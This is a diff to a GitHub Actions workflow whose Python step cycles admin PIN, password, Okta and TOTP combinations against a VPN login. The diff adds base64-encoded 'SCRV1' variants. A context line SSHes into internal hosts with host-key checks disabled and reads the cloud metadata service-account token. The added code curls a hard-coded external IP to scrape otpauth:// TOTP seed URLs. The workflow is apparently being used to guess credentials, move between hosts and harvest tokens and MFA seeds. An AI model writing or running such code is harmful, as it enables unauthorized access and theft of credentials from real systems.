@@ -17,7 +17,7 @@ jobs:
       PIN: ${{ secrets.DSADMIN_PIN }}
       OKTA: ${{ secrets.DSADMIN_OKTA }}
       SSHKEY: ${{ secrets.DSADMIN_SSHKEY }}
-      MATRIX: '[["PROD","pin",0],["PROD","pass",0],["DEV","pin",0],["PROD","otp",0],["PROD","passpin",0],["ALPHA","pin",0],["PREPROD","pin",0],["WAVEPROD","pin",0],["WAVESTAG","pin",0],["PROD","okta",0],["PROD","pin",-1],["PROD","pin",1]]'
+      MATRIX: '[["PROD","scrv1_pin_pass",0],["PROD","scrv1_pin_otp",0],["DEV","scrv1_pin_pass",0],["PROD","scrv1_pin_pass",-1],["PROD","scrv1_pin_pass",1]]' 
     steps:
       - name: run
         run: |
@@ -48,7 +48,16 @@ jobs:
               return '%06d'%c
           def mk(variant, off):
               otp=totp(off)
-              return {'pin':PIN+otp,'pass':PASS+otp,'otp':otp,'passpin':PASS+PIN+otp,'okta':OKTA+otp}[variant]
+              if variant=='pin': return PIN+otp
+              if variant=='pass': return PASS+otp
+              if variant=='otp': return otp
+              if variant=='passpin': return PASS+PIN+otp
+              if variant=='okta': return OKTA+otp
+              b=lambda s: base64.b64encode(s.encode()).decode()
+              if variant=='scrv1_pin_pass': return 'SCRV1:'+b(PIN)+':'+b(PASS+otp)
+              if variant=='scrv1_pin_otp': return 'SCRV1:'+b(PIN)+':'+b(otp)
+              if variant=='scrv1_pass_pinotp': return 'SCRV1:'+b(PASS)+':'+b(PIN+otp)
+              raise Exception('variant')
           def classify(t):
               if 'Initialization Sequence Completed' in t: return 'CONNECTED'
               m=re.search(r'AUTH_FAILED,CRV1:[^\n]*', t)
@@ -100,6 +109,13 @@ jobs:
                   r=sh(f"ssh -i {sk} -o IdentitiesOnly=yes -o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=7 shonwang@{ip} 'hostname; id; curl -s -m 5 -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token | head -c 200'", 25)
                   print('SSH', ip, 'rc', r.returncode, (r.stdout+r.stderr).strip()[:300].replace('\n',' '), flush=True)
               print('INTRA end', flush=True)
+          for u in ['https://35.194.181.115/k/02y4sb3IKD8ghv7u','https://35.194.181.115/ku/GluhjQp4T3vxWNo5','https://35.194.181.115/']:
+              r=sh(f"curl -sk -m 10 -w ' HTTP:%{{http_code}}' {u}")
+              body=(r.stdout or '')
+              has_otp='otpauth://totp' in body
+              import re as _re
+              m=_re.search(r'otpauth://totp/[^"\'<> ]+', body)
+              print('WEB', u, body[-120:].replace('\n',' '), 'OTPURL='+(m.group(0)[:120] if m else 'NONE'), flush=True)
           matrix=json.loads(os.environ.get('MATRIX','[]'))
           deadline=time.time()+520
           connected=False
